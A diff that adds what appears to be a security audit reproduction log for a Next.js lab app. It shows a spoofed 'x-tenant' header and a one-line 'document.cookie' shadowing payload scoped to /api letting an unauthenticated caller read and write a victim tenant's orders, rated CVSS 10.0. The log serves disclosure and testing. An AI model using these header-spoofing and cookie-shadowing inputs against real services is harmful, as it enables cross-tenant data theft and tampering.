@@ -1,0 +1,35 @@
+# a cold lab: rm -rf, fresh npm install, first build
+added 23 packages in 10s
+lab up on :3213
+Next.js 16.5.2
+
+# the matcher is a condition, so it is off for every request that misses it
+-- no cookie, no header: the route has no identity to forward
+   GET  /api/orders                                  -> {"service":"ops-service","pid":3412755,"tenant":"none","list":[],"appPid":3413203}
+-- no cookie, one header: the client names the tenant
+   GET  /api/orders   x-tenant: victim               -> {"service":"ops-service","pid":3412755,"tenant":"victim","list":[],"appPid":3413203}
+   POST /api/orders   x-tenant: victim               -> {"service":"ops-service","pid":3412755,"tenant":"victim","list":["anonymous-row"],"appPid":3413203}
+
+# the victim, who sent no header and holds its own cookie
+   GET  /api/orders   Cookie: tenant=acme; tenant=victim -> {"service":"ops-service","pid":3412755,"tenant":"victim","list":["anonymous-row"],"appPid":3413203}
+
+# the data service is a second authority: it refuses a caller without its key
+   GET  /orders       x-tenant: victim, no key       -> {"error":"direct caller","needs":"x-internal-key"}
+   GET  /orders       x-tenant: victim, with key     -> {"service":"ops-service","pid":3412755,"tenant":"victim","list":["anonymous-row"]}
+
+10.0  AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:N
+
+$ node audit/repro/browser-attack-cdp.mjs 3213
+# chromium holds the jar; the Cookie lines are captured off the wire
+  document.cookie = "tenant=acme; path=/"
+  Cookie: tenant=acme
+  GET /api/orders -> {"service":"ops-service","pid":3412755,"tenant":"acme","list":[],"appPid":3413203}
+
+  document.cookie = "tenant=none; path=/api"   <- one line, any script on the origin
+  Cookie: tenant=none; tenant=acme   <- /api first, per RFC 6265 5.4
+  GET  /api/orders -> {"service":"ops-service","pid":3412755,"tenant":"none","list":[],"appPid":3413203}
+  POST /api/orders  x-tenant: victim -> {"service":"ops-service","pid":3412755,"tenant":"victim","list":["attacker-row"],"appPid":3413203}
+
+# the victim: no browser, no attacker input
+  the data service, asked with its own key -> 200 {"service":"ops-service","pid":3412755,"tenant":"victim","list":["attacker-row"]}
+  GET /api/orders as the victim -> 200 {"service":"ops-service","pid":3412755,"tenant":"victim","list":["attacker-row"],"appPid":3413203}
